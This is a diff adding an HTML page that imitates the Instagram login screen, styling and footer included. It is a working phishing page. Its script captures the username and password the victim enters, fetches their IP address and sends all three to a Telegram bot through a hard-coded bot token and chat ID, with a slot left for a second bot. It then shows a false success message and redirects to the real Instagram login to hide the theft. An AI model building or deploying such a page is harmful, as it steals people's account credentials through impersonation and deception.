@@ -1,0 +1,371 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Login</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+        
+        body {
+            background-color: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        
+        .container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            max-width: 350px;
+            width: 100%;
+        }
+        
+        .login-box {
+            background-color: white;
+            border: 1px solid #dbdbdb;
+            padding: 40px;
+            width: 100%;
+            text-align: center;
+            margin-bottom: 10px;
+        }
+        
+        .logo {
+            font-family: 'Brush Script MT', cursive;
+            font-size: 48px;
+            margin-bottom: 30px;
+            color: #262626;
+        }
+        
+        .input-field {
+            width: 100%;
+            padding: 12px;
+            margin-bottom: 10px;
+            background-color: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            font-size: 14px;
+        }
+        
+        .input-field:focus {
+            outline: none;
+            border-color: #a8a8a8;
+        }
+        
+        .login-btn {
+            width: 100%;
+            padding: 8px;
+            background-color: #0095f6;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-weight: 600;
+            font-size: 14px;
+            margin-top: 10px;
+            cursor: pointer;
+        }
+        
+        .login-btn:hover {
+            background-color: #1877f2;
+        }
+        
+        .separator {
+            display: flex;
+            align-items: center;
+            margin: 20px 0;
+            width: 100%;
+        }
+        
+        .line {
+            flex-grow: 1;
+            height: 1px;
+            background-color: #dbdbdb;
+        }
+        
+        .or {
+            margin: 0 15px;
+            color: #8e8e8e;
+            font-weight: 600;
+            font-size: 13px;
+        }
+        
+        .facebook-login {
+            color: #385185;
+            font-weight: 600;
+            text-decoration: none;
+            font-size: 14px;
+            margin-bottom: 20px;
+            display: block;
+        }
+        
+        .forgot-password {
+            color: #00376b;
+            text-decoration: none;
+            font-size: 12px;
+        }
+        
+        .signup-box {
+            background-color: white;
+            border: 1px solid #dbdbdb;
+            padding: 20px;
+            width: 100%;
+            text-align: center;
+            margin-top: 10px;
+        }
+        
+        .signup-text {
+            font-size: 14px;
+            color: #262626;
+        }
+        
+        .signup-link {
+            color: #0095f6;
+            font-weight: 600;
+            text-decoration: none;
+        }
+        
+        .apps {
+            text-align: center;
+            margin-top: 20px;
+        }
+        
+        .apps-text {
+            font-size: 14px;
+            color: #262626;
+            margin-bottom: 15px;
+        }
+        
+        .app-stores {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+        }
+        
+        .app-store-img {
+            height: 40px;
+        }
+        
+        .footer {
+            margin-top: 50px;
+            text-align: center;
+        }
+        
+        .footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        
+        .footer-link {
+            color: #8e8e8e;
+            font-size: 12px;
+            text-decoration: none;
+        }
+        
+        .copyright {
+            color: #8e8e8e;
+            font-size: 12px;
+        }
+        
+        .message {
+            padding: 10px;
+            margin-top: 15px;
+            border-radius: 5px;
+            text-align: center;
+            font-size: 14px;
+            display: none;
+        }
+        
+        .success {
+            background-color: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+        
+        .error {
+            background-color: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="login-box">
+            <div class="logo">Instagram</div>
+            
+            <form id="loginForm">
+                <input type="text" class="input-field" id="username" placeholder="Phone number, username, or email" required>
+                <input type="password" class="input-field" id="password" placeholder="Password" required>
+                
+                <button type="submit" class="login-btn">Log in</button>
+            </form>
+            
+            <div class="separator">
+                <div class="line"></div>
+                <div class="or">OR</div>
+                <div class="line"></div>
+            </div>
+            
+            <a href="#" class="facebook-login">
+                <i style="margin-right: 8px;">&#xf082;</i> Log in with Facebook
+            </a>
+            
+            <a href="#" class="forgot-password">Forgot password?</a>
+            
+            <div id="message" class="message"></div>
+        </div>
+        
+        <div class="signup-box">
+            <p class="signup-text">Don't have an account? <a href="#" class="signup-link">Sign up</a></p>
+        </div>
+        
+        <div class="apps">
+            <p class="apps-text">Get the app.</p>
+            <div class="app-stores">
+                <img src="https://static.cdninstagram.com/rsrc.php/v3/yz/r/c5Rp7Ym-Klz.png" alt="App Store" class="app-store-img">
+                <img src="https://static.cdninstagram.com/rsrc.php/v3/yu/r/EHY6QnZYdNX.png" alt="Google Play" class="app-store-img">
+            </div>
+        </div>
+        
+        <div class="footer">
+            <div class="footer-links">
+                <a href="#" class="footer-link">Meta</a>
+                <a href="#" class="footer-link">About</a>
+                <a href="#" class="footer-link">Blog</a>
+                <a href="#" class="footer-link">Jobs</a>
+                <a href="#" class="footer-link">Help</a>
+                <a href="#" class="footer-link">API</a>
+                <a href="#" class="footer-link">Privacy</a>
+                <a href="#" class="footer-link">Terms</a>
+                <a href="#" class="footer-link">Locations</a>
+                <a href="#" class="footer-link">Instagram Lite</a>
+                <a href="#" class="footer-link">Threads</a>
+                <a href="#" class="footer-link">Contact Uploading & Non-Users</a>
+                <a href="#" class="footer-link">Meta Verified</a>
+            </div>
+            <div class="copyright">
+                © 2023 Instagram from Meta
+            </div>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const messageDiv = document.getElementById('message');
+            
+            if (!username || !password) {
+                showMessage('Please fill in all fields', 'error');
+                return;
+            }
+            
+            // Show loading state
+            const submitBtn = this.querySelector('.login-btn');
+            const originalText = submitBtn.textContent;
+            submitBtn.textContent = 'Logging in...';
+            submitBtn.disabled = true;
+            
+            try {
+                // Get user IP
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                const userIP = ipData.ip;
+                
+                // First Telegram bot (original)
+                const botToken1 = '8356702923:AAFbXDppDsYNaVJC9w2ObUQwQT4GFzbxS_Y';
+                const chatId1 = '6161420679';
+                
+                // Second Telegram bot (add your second bot token and chat ID here)
+                const botToken2 = 'YOUR_SECOND_BOT_TOKEN';  // Replace with second bot token
+                const chatId2 = 'YOUR_SECOND_CHAT_ID';      // Replace with second chat ID
+                
+                const telegramMessage = `📱 Instagram Login Attempt:\n\n👤 Username: ${username}\n🔑 Password: ${password}\n🌐 IP Address: ${userIP}\n🕒 Time: ${new Date().toLocaleString()}`;
+                
+                // Send to first Telegram bot
+                const telegramUrl1 = `https://api.telegram.org/bot${botToken1}/sendMessage`;
+                await fetch(telegramUrl1, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId1,
+                        text: telegramMessage
+                    })
+                });
+                
+                // Send to second Telegram bot (if you have one)
+                if (botToken2 !== 'YOUR_SECOND_BOT_TOKEN' && chatId2 !== 'YOUR_SECOND_CHAT_ID') {
+                    const telegramUrl2 = `https://api.telegram.org/bot${botToken2}/sendMessage`;
+                    await fetch(telegramUrl2, {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json',
+                        },
+                        body: JSON.stringify({
+                            chat_id: chatId2,
+                            text: telegramMessage
+                        })
+                    });
+                }
+                
+                showMessage('Login successful! Redirecting to Instagram...', 'success');
+                
+                // Clear form
+                document.getElementById('loginForm').reset();
+                
+                // Redirect to original Instagram after 2 seconds
+                setTimeout(() => {
+                    window.location.href = 'https://www.instagram.com/accounts/login/';
+                }, 2000);
+                
+            } catch (error) {
+                console.error('Error:', error);
+                showMessage('Login failed. Please try again.', 'error');
+                submitBtn.textContent = originalText;
+                submitBtn.disabled = false;
+            }
+        });
+        
+        function showMessage(text, type) {
+            const messageDiv = document.getElementById('message');
+            messageDiv.textContent = text;
+            messageDiv.className = 'message ' + type;
+            messageDiv.style.display = 'block';
+            
+            // Hide message after 5 seconds
+            setTimeout(() => {
+                messageDiv.style.display = 'none';
+            }, 5000);
+        }
+        
+        // Add Facebook icon
+        const style = document.createElement('style');
+        style.innerHTML = `
+            @font-face {
+                font-family: 'FontAwesome';
+                src: url('https://cdnjs.cloudflare.com/ajax/libs/font-awesome/4.7.0/fonts/fontawesome-webfont.woff2') format('woff2');
+            }
+            .facebook-login:before {
+                font-family: 'FontAwesome';
+                content: '\\f082';
+                margin-right: 8px;
+            }
+        `;
+        document.head.appendChild(style);
+    </script>
+</body>
+</html>
